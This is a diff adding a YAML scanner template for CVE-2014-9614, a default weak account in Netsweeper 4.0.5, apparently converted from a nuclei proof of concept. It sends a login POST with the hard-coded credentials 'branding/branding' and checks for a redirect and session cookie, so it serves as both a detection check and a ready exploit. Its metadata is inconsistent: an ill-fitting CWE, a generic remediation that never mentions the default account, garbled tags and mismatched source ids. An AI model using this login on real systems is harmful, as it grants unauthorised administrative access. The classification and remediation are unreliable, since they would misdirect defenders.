@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-17331'
+Name: 'Netsweeper 4.0.5 - Default Weak Account'
+CVEId: 'CVE-2014-9614'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/webadmin/auth/verification.php'
+    Headers: |-
+      Origin: {{BaseURL}}
+      Referer: {{BaseURL}}/webadmin/start/
+    PostData: |-
+      login=branding&password=branding&Submit=Login
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      302
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains_any
+    Content: |-
+      Location: ../common/
+      Location: ../start/
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains_any
+    Content: |-
+      Set-Cookie: webadminU=
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Netsweeper 4.0.5 - Default Weak Account
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-30162），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-30162）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=130162
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Netsweeper 4.0.5 - Default Weak Account
+    Description: |
+      【语料描述】Netsweeper 4.0.5 - Default Weak Account
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-30162），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-30162）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Netsweeper 4.0.5 - Default Weak Account
+    Description: |
+      [Corpus] Netsweeper 4.0.5 - Default Weak Account (xsssql aid-30162). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 3 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
